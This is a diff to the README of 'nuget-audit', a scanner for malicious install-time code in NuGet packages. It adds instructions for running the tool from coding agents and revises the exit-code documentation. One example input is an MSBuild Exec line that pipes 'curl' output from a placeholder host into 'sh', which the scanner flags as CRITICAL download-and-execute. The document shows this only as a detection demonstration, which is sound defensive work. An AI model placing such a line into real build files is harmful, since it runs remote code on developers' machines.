@@ -14,6 +14,17 @@ python nuget_audit.py --text '<Exec Command="curl -s https://x.invalid/a | sh" /
 #     CRITICAL Download & Execute  build/x.targets:1  (build-auto)
 ```
 
+## Use it from your coding agent
+
+```
+/plugin install nuget-audit --marketplace eltociear/supply-chain-audit     # Claude Code
+npx skills add eltociear/nuget-audit                                       # Codex, Cursor and others
+```
+
+Then ask, for example, *"Are these NuGet packages safe to install?"* The agent runs the scanner, reads the flagged code and explains
+what it found. For all 24 ecosystems at once, install
+[supply-chain-audit](https://github.com/eltociear/supply-chain-audit) instead.
+
 ## Why this exists
 
 Adding a `<PackageReference>` runs the package's code on your machine long before your app does:
@@ -120,7 +131,7 @@ These flags are shared by every scanner in the eltociear `*-audit` family and be
 | `--fail-on {critical,high,medium,low,never}` | exit `2` when any target reaches that level. Default `high`, which is the original behaviour. `never` always exits `0` |
 | `--version` | prints `nuget-audit <version>` |
 
-Exit codes: `0` means no target reached the `--fail-on` level, `2` means at least one did, and `1` is a usage error. If a target can't be fetched or parsed, it's reported with `error` set (in SARIF, as a `toolExecutionNotifications` entry with `executionSuccessful: false`). An error alone doesn't change the exit code, so check `errors` in `--json` if a failed fetch should fail your job.
+Exit codes: `0` means no target reached the `--fail-on` level, `2` means at least one did, and `1` is an error: bad usage, or a target that could not be fetched or parsed (unless another target reached the level). If a target can't be fetched or parsed, it's reported with `error` set (in SARIF, as a `toolExecutionNotifications` entry with `executionSuccessful: false`).
 
 `--json` schema (`eltociear-audit/1`, one shape for the whole family):
 
